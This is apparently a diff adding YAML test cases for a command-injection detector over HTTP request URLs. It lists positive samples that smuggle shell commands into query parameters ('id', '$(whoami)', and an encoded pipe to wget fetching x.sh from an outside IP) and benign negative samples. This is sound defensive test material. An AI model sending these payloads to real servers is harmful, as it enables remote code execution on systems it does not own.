@@ -1,0 +1,14 @@
+positive:
+  - name: semicolon then id
+    event: {category: http, details: {url: "/ping.php?host=127.0.0.1;id"}}
+  - name: encoded pipe to wget
+    event: {category: http, details: {url: "/cgi-bin/test?ip=1%7Cwget%20http://198.51.100.7/x.sh"}}
+  - name: command substitution
+    event: {category: http, details: {url: "/api/run?name=$(whoami)"}}
+negative:
+  - name: an ampersand between parameters
+    event: {category: http, details: {url: "/search?q=cats&page=2"}}
+  - name: the word id in a parameter name
+    event: {category: http, details: {url: "/item?id=5;view=full"}}
+  - name: double ampersand before an id parameter
+    event: {category: http, details: {url: "/ad/frame.html&&id=9030231&cb=307155877"}}
